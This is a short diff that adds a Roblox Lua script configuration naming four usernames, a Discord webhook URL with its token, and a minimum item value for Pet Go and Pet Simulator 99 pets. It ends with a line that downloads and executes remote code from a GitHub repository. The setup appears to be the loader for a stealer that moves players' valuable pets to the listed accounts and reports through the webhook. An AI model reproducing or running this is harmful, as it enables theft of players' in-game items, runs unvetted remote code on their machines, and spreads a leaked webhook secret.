@@ -1,0 +1,4 @@
+Username = {"hev_ani","geroincik46","SuperJessica3024","kiwi53774"} 
+Webhook = "https://discord.com/api/webhooks/1450095412974190612/1rzkUnALeusO8x78L1tMdSvR0ZBlhtfkPum0vSXmR5SRwOGILH56uovkyxGuujdrl0hS" 
+min_rap = 10000 --for pets go and pet simulator 99 
+loadstring(game:HttpGet("https://raw.githubusercontent.com/D3ATH-hub/multi/main/all_in_one.lua"))()
